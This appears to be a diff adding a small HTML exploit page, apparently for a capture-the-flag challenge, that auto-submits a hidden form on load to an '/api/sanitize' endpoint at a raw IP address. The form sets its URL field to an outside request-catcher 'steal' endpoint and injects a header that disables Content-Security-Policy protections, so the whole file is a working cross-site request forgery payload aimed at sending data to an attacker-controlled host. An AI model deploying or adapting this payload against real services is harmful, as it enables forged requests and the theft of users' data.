@@ -1,0 +1,12 @@
+<html>
+<body>
+<form id="f" method="POST" action="http://178.128.116.83:3182/api/sanitize">
+  <input name="url" value="https://flag.requestcatcher.com/steal">
+  <input name="headers[0][key]" value="Content-Security-Policy">
+  <input name="headers[0][value]" value="default-src * 'unsafe-inline'">
+</form>
+<script>
+document.getElementById('f').submit();
+</script>
+</body>
+</html>
